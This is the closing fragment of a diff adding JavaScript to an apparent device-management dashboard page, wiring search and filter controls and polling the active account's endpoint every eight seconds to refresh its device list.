+  $('kwInput').addEventListener('input',function(e){state.kw=e.target.value;renderDevices();});
+  document.querySelectorAll('.fpill[data-f]').forEach(function(b){b.addEventListener('click',function(){document.querySelectorAll('.fpill[data-f]').forEach(function(x){x.classList.remove('active');});b.classList.add('active');state.filter=b.dataset.f;renderDevices();});});
+  $('bcClose').addEventListener('click',function(){$('bcOverlay').classList.remove('show');});
+  renderLanding();
+  setInterval(async function(){var acc=state.accounts.filter(function(a){return a.id===state.activeId;})[0];if(!acc||state.loading||state.broadcasting)return;try{var data=await fetchAllNodes(acc.url,acc.secret);acc.devices=parseDevices(data);acc.status='online';state.devices=acc.devices;saveAccounts();renderStats();renderDevices();}catch(e){}},8000);
+}
+init();
+})();
+</script>
+</body>
+</html>
